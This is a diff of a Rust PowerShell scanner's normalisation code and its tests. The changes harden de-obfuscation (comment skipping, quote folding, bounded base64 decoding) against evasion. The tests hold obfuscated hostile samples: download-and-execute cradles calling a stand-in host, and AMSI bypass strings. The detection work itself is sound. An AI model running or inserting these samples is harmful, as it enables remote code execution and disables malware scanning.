@@ -3,7 +3,10 @@
 
 #![forbid(unsafe_code)]
 
-use regex_automata::meta::Builder as RegexBuilder;
+use std::collections::HashMap;
+use std::sync::{Arc, OnceLock, RwLock};
+
+use regex_automata::meta::{Builder as RegexBuilder, Regex};
 use schemars::JsonSchema;
 use serde::{Deserialize, Serialize};
 use sha2::{Digest, Sha256};
@@ -14,8 +17,46 @@ use crate::context::cmdline::{decode_base64_utf8, decode_base64_utf16le};
 pub const BUILTIN_AMSI_PACK_VERSION: &str = "1.0.0";
 /// Maximum input buffer normalised by [`normalize_powershell_content`] (256 KiB).
 pub const MAX_NORMALIZE_BYTES: usize = 256 * 1024;
+/// Maximum total decoded bytes appended from embedded `FromBase64String(...)` blobs.
+const MAX_DECODED_BASE64_BYTES: usize = MAX_NORMALIZE_BYTES;
+/// Maximum `FromBase64String(` occurrences scanned per buffer.
+const MAX_BASE64_MATCHES: usize = 256;
 /// Maximum compiled regex DFA size for AMSI content rules (256 KiB).
 const MAX_REGEX_DFA_BYTES: usize = 256 * 1024;
+/// Maximum number of compiled regex patterns retained in the process-wide cache.
+const MAX_REGEX_CACHE_ENTRIES: usize = 512;
+
+type CompiledRegexCache = RwLock<HashMap<String, Option<Arc<Regex>>>>;
+
+static REGEX_CACHE: OnceLock<CompiledRegexCache> = OnceLock::new();
+
+fn compiled_regex(pattern: &str) -> Option<Arc<Regex>> {
+    let cache = REGEX_CACHE.get_or_init(|| RwLock::new(HashMap::new()));
+    if let Some(hit) = cache
+        .read()
+        .unwrap_or_else(std::sync::PoisonError::into_inner)
+        .get(pattern)
+    {
+        return hit.clone();
+    }
+
+    let mut cfg = regex_automata::meta::Config::new();
+    cfg = cfg.dfa_size_limit(Some(MAX_REGEX_DFA_BYTES));
+    let compiled = RegexBuilder::new()
+        .configure(cfg)
+        .build(pattern)
+        .ok()
+        .map(Arc::new);
+
+    let mut guard = cache
+        .write()
+        .unwrap_or_else(std::sync::PoisonError::into_inner);
+    if guard.len() >= MAX_REGEX_CACHE_ENTRIES && !guard.contains_key(pattern) {
+        guard.clear();
+    }
+    guard.insert(pattern.to_owned(), compiled.clone());
+    compiled
+}
 
 /// AMSI `appName` scope targeted by a [`ContentRule`] (#96).
 #[derive(Clone, Copy, Debug, Default, PartialEq, Eq, Hash, Serialize, Deserialize, JsonSchema)]
@@ -183,32 +224,48 @@ pub fn normalize_powershell_content(raw: &str) -> String {
     let joined = fold_string_concat(&de_ticked);
     let mut normalized = collapse_and_lower(&joined);
 
-    // Best-effort non-executing decode of FromBase64String('...') blobs.
+    // Best-effort non-executing decode of FromBase64String('...') blobs,
+    // bounded by total decoded bytes and a generous scan cap so leading dummy
+    // calls cannot suppress decoding of later payloads.
     let mut decoded_fragments = Vec::new();
     let lower = joined.to_ascii_lowercase();
     let marker = "frombase64string(";
     let mut search_from = 0usize;
-    let mut count = 0usize;
-    while count < 4 {
+    let mut scanned = 0usize;
+    let mut decoded_bytes = 0usize;
+    while scanned < MAX_BASE64_MATCHES && decoded_bytes < MAX_DECODED_BASE64_BYTES {
         let Some(rel) = lower[search_from..].find(marker) else {
             break;
         };
         let start = search_from + rel + marker.len();
         let rest = &joined[start..];
         let trimmed = rest.trim_start();
+        let ws_len = rest.len() - trimmed.len();
+        let mut next_search = start;
         if let Some(quote) = trimmed.chars().next().filter(|c| *c == '\'' || *c == '"') {
             let inner = &trimmed[1..];
             if let Some(end) = inner.find(quote) {
+                next_search = start + ws_len + 1 + end + 1;
                 let candidate = &inner[..end];
                 if let Some(decoded) =
                     decode_base64_utf8(candidate).or_else(|| decode_base64_utf16le(candidate))
                 {
-                    decoded_fragments.push(collapse_and_lower(&decoded));
+                    let frag_full = collapse_and_lower(&fold_string_concat(
+                        &strip_powershell_backticks(&decoded),
+                    ));
+                    if !frag_full.is_empty() {
+                        let remaining = MAX_DECODED_BASE64_BYTES.saturating_sub(decoded_bytes);
+                        let bounded_frag = truncate_utf8(&frag_full, remaining);
+                        if !bounded_frag.is_empty() {
+                            decoded_bytes += bounded_frag.len();
+                            decoded_fragments.push(bounded_frag.to_owned());
+                        }
+                    }
                 }
             }
         }
-        search_from = start;
-        count += 1;
+        search_from = next_search;
+        scanned += 1;
     }
 
     for frag in decoded_fragments {
@@ -406,12 +463,7 @@ pub(crate) fn matcher_matches(matcher: &ContentRuleMatch, normalized: &str, dige
             !needle_lower.is_empty() && normalized.contains(&needle_lower)
         }
         ContentRuleMatch::Regex { pattern } => {
-            let mut cfg = regex_automata::meta::Config::new();
-            cfg = cfg.dfa_size_limit(Some(MAX_REGEX_DFA_BYTES));
-            RegexBuilder::new()
-                .configure(cfg)
-                .build(pattern)
-                .is_ok_and(|re| re.is_match(normalized))
+            compiled_regex(pattern).is_some_and(|re| re.is_match(normalized))
         }
         ContentRuleMatch::TokenSequence { tokens } => {
             if tokens.is_empty() {
@@ -444,20 +496,58 @@ fn truncate_utf8(s: &str, max_bytes: usize) -> &str {
     &s[..idx]
 }
 
+fn is_ps_comment_boundary(c: char) -> bool {
+    c.is_whitespace()
+        || matches!(
+            c,
+            ';' | '(' | ')' | '{' | '}' | '[' | ']' | '|' | ',' | '\'' | '"'
+        )
+}
+
 fn strip_powershell_backticks(s: &str) -> String {
     let mut out = String::with_capacity(s.len());
     let mut chars = s.chars().peekable();
     let mut in_single_quote = false;
     let mut in_double_quote = false;
+    let mut prev: Option<char> = None;
     while let Some(c) = chars.next() {
+        if !in_single_quote && !in_double_quote {
+            // Skip `<# ... #>` block comments so quotes inside them cannot desync quote state.
+            if c == '<' && chars.peek() == Some(&'#') {
+                chars.next();
+                while let Some(bc) = chars.next() {
+                    if bc == '#' && chars.peek() == Some(&'>') {
+                        chars.next();
+                        break;
+                    }
+                }
+                out.push(' ');
+                prev = Some(' ');
+                continue;
+            }
+            // Skip `# ... \n` line comments at token boundaries (leaving `#` inside barewords/URLs intact).
+            if c == '#' && prev.is_none_or(is_ps_comment_boundary) {
+                while let Some(&lc) = chars.peek() {
+                    if matches!(lc, '\n' | '\r') {
+                        break;
+                    }
+                    chars.next();
+                }
+                out.push(' ');
+                prev = Some(' ');
+                continue;
+            }
+        }
         if c == '\'' && !in_double_quote {
             in_single_quote = !in_single_quote;
             out.push(c);
+            prev = Some(c);
             continue;
         }
         if c == '"' && !in_single_quote {
             in_double_quote = !in_double_quote;
             out.push(c);
+            prev = Some(c);
             continue;
         }
         if !in_single_quote && c == '`' {
@@ -465,49 +555,83 @@ fn strip_powershell_backticks(s: &str) -> String {
                 Some('n' | 'r' | 't') if in_double_quote => {
                     chars.next();
                     out.push(' ');
+                    prev = Some(' ');
                 }
                 Some(next) => {
                     chars.next();
                     out.push(next);
+                    prev = Some(next);
                 }
                 None => {}
             }
         } else {
             out.push(c);
+            prev = Some(c);
         }
     }
     out
 }
 
 fn fold_string_concat(s: &str) -> String {
-    // Collapse simple adjacent `'foo' + 'bar'` and `"foo" + "bar"` concatenations
-    // used to evade naive string matching (e.g. `'Amsi'+'Utils'`).
+    // Collapse adjacent `'foo' + 'bar'`, `"foo" + "bar"`, `'foo' + "bar"`, and
+    // `"foo" + 'bar'` concatenations used to evade naive string matching
+    // (e.g. `'Amsi' + "Utils"`), normalising the closing quote to match the
+    // opening quote so downstream extractors (like `FromBase64String`) see a
+    // balanced literal.
     let bytes = s.as_bytes();
     let mut out = String::with_capacity(s.len());
     let mut i = 0usize;
+    let mut active_quote: Option<u8> = None;
+    let mut emitted_open: u8 = b'\'';
+    let mut just_opened = false;
     while i < bytes.len() {
         let ch = s[i..].chars().next().unwrap_or('\0');
         let ch_len = ch.len_utf8();
-        if ch == '\'' || ch == '"' {
-            // Check if this closing quote is followed by optional whitespace, `+`,
-            // optional whitespace, and the same opening quote.
-            let mut j = i + 1;
-            while j < bytes.len() && bytes[j].is_ascii_whitespace() {
-                j += 1;
-            }
-            if j < bytes.len() && bytes[j] == b'+' {
-                j += 1;
+        if let Some(q) = active_quote {
+            if ch_len == 1 && bytes[i] == q {
+                if !just_opened && bytes.get(i + 1) == Some(&q) {
+                    // Doubled quote escape inside a string literal (`''` or `""`).
+                    out.push(ch);
+                    out.push(ch);
+                    i += 2;
+                    continue;
+                }
+                // Check if this closing quote is followed by optional whitespace,
+                // `+`, optional whitespace, and either a single or double opening quote.
+                let mut j = i + 1;
                 while j < bytes.len() && bytes[j].is_ascii_whitespace() {
                     j += 1;
                 }
-                if j < bytes.len() && bytes[j] == ch as u8 {
-                    i = j + 1;
-                    continue;
+                if j < bytes.len() && bytes[j] == b'+' {
+                    j += 1;
+                    while j < bytes.len() && bytes[j].is_ascii_whitespace() {
+                        j += 1;
+                    }
+                    if j < bytes.len() && matches!(bytes[j], b'\'' | b'"') {
+                        active_quote = Some(bytes[j]);
+                        just_opened = true;
+                        i = j + 1;
+                        continue;
+                    }
                 }
+                out.push(emitted_open as char);
+                active_quote = None;
+                just_opened = false;
+                i += 1;
+                continue;
             }
+            just_opened = false;
+            out.push(ch);
+            i += ch_len;
+        } else {
+            if ch == '\'' || ch == '"' {
+                active_quote = Some(ch as u8);
+                emitted_open = ch as u8;
+                just_opened = true;
+            }
+            out.push(ch);
+            i += ch_len;
         }
-        out.push(ch);
-        i += ch_len;
     }
     out
 }
@@ -618,5 +742,137 @@ mod tests {
         }];
         let eval = evaluate_content_rules("PowerShell_7", "write-host 'Hello'", &rules);
         assert_eq!(eval.action, Some(ContentRuleAction::Block));
+    }
+
+    #[test]
+    fn comments_with_quotes_do_not_desync_backtick_stripping() {
+        let pack = builtin_dynamic_code_pack();
+
+        // Leading `# '` line comment must not leave `in_single_quote = true`.
+        let line_comment = "# don't strip?\nI`nv`oke-Ex`pr`ession (New-Object Net.WebClient).Do`wn`loadString('https://example.invalid/a.ps1')";
+        let eval1 = evaluate_content_rules("PowerShell_7", line_comment, &pack.rules);
+        assert_eq!(eval1.action, Some(ContentRuleAction::Block));
+        assert!(
+            eval1
+                .matched_rule_ids
+                .iter()
+                .any(|id| id.contains("cradle"))
+        );
+
+        // `#` after `;` with CRLF and a stray quote.
+        let semi_comment = "$x=1;# '\r\nI`EX (i`wr https://example.invalid/p.ps1)";
+        let eval2 = evaluate_content_rules("PowerShell_7", semi_comment, &pack.rules);
+        assert_eq!(eval2.action, Some(ContentRuleAction::Block));
+
+        // Block comment `<# ... #>` with stray quote and `##>` inside.
+        let block_comment =
+            "<# don't desync ##> I`EX (i`wr https://example.invalid/p.ps1 -UseBasicParsing)";
+        let eval3 = evaluate_content_rules("PowerShell_7", block_comment, &pack.rules);
+        assert_eq!(eval3.action, Some(ContentRuleAction::Block));
+
+        // Block comment splitting string concatenation still folds.
+        let comment_concat =
+            "[Ref].Assembly.GetType('System.Management.Automation.' <# ' #> + 'Amsi' + \"Utils\")";
+        let eval4 = evaluate_content_rules("PowerShell_7", comment_concat, &pack.rules);
+        assert_eq!(eval4.action, Some(ContentRuleAction::Block));
+        assert!(
+            eval4
+                .matched_rule_ids
+                .contains(&"amsi.bypass.amsi_utils".to_owned())
+        );
+
+        // `#` inside an unquoted URL must NOT truncate the trailing `| iex`.
+        let url_hash = "iwr https://example.invalid/p.ps1#frag | iex";
+        let eval5 = evaluate_content_rules("PowerShell_7", url_hash, &pack.rules);
+        assert_eq!(eval5.action, Some(ContentRuleAction::Block));
+
+        // Unclosed block comment and EOF line comment never panic.
+        let _ = normalize_powershell_content("<# ' unclosed");
+        let _ = normalize_powershell_content("Write-Host ok # trailing '");
+        let _ = normalize_powershell_content("Write-Host '#not a comment' \"<#also not#>\"");
+    }
+
+    #[test]
+    fn mixed_single_and_double_quote_concat_folds_cleanly() {
+        let pack = builtin_dynamic_code_pack();
+
+        for script in [
+            r#"[Ref].Assembly.GetType('Amsi' + "Utils")"#,
+            r#"[Ref].Assembly.GetType("Amsi" + 'Utils')"#,
+            r#"[Ref].Assembly.GetType("" + 'A' + "m" + "" + 's' + "i" + 'Utils')"#,
+            r#"[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('QW1zaV' + "NjYW5CdWZmZXI="))"#,
+        ] {
+            let eval = evaluate_content_rules("PowerShell_7", script, &pack.rules);
+            assert_eq!(
+                eval.action,
+                Some(ContentRuleAction::Block),
+                "expected block for `{script}`"
+            );
+        }
+
+        // Doubled quote escapes and embedded opposite quotes stay intact.
+        let norm = normalize_powershell_content(r#"'it''s' + " ok" 'say "hi"' + "!""#);
+        assert!(norm.contains("'it''s ok'"), "got: {norm}");
+        assert!(norm.contains("'say \"hi\"!'"), "got: {norm}");
+    }
+
+    #[test]
+    fn frombase64string_decoding_is_byte_bounded_not_stopped_at_four_matches() {
+        use base64::Engine as _;
+        let pack = builtin_dynamic_code_pack();
+
+        // Prepend 10 dummy FromBase64String calls before the real payload.
+        let mut script = String::new();
+        for _ in 0..10 {
+            script.push_str("[Convert]::FromBase64String('YQ=='); ");
+        }
+        // UTF-16LE base64 of "A`msiS`canB`uffer"
+        let utf16: Vec<u8> = "A`msiS`canB`uffer"
+            .encode_utf16()
+            .flat_map(u16::to_le_bytes)
+            .collect();
+        let b64 = base64::engine::general_purpose::STANDARD.encode(utf16);
+        script.push_str(&format!("[Convert]::FromBase64String(\"{b64}\")"));
+
+        let eval = evaluate_content_rules("PowerShell_7", &script, &pack.rules);
+        assert_eq!(eval.action, Some(ContentRuleAction::Block));
+        assert!(
+            eval.matched_rule_ids
+                .contains(&"amsi.bypass.amsi_scan_buffer".to_owned())
+        );
+
+        // Byte bound prevents unbounded output growth across many large blobs.
+        let chunk = base64::engine::general_purpose::STANDARD.encode("x".repeat(4000));
+        let mut huge = String::new();
+        for _ in 0..80 {
+            huge.push_str("[Convert]::FromBase64String('");
+            huge.push_str(&chunk);
+            huge.push_str("');");
+        }
+        let norm_huge = normalize_powershell_content(&huge);
+        assert!(
+            norm_huge.len() <= MAX_NORMALIZE_BYTES + MAX_DECODED_BASE64_BYTES + 1024,
+            "normalized length {} exceeded bound",
+            norm_huge.len()
+        );
+    }
+
+    #[test]
+    fn regex_cache_reuses_compiled_patterns_and_caches_invalid_patterns() {
+        let pattern = r"amsi_cache_test_[a-z]+";
+        let first = compiled_regex(pattern).expect("valid regex compiles");
+        let second = compiled_regex(pattern).expect("cached regex hits");
+        assert!(Arc::ptr_eq(&first, &second));
+
+        // Invalid regex returns None and does not panic.
+        assert!(compiled_regex("[unclosed").is_none());
+        assert!(compiled_regex("[unclosed").is_none());
+        assert!(!matcher_matches(
+            &ContentRuleMatch::Regex {
+                pattern: "[unclosed".to_owned(),
+            },
+            "anything",
+            "",
+        ));
     }
 }
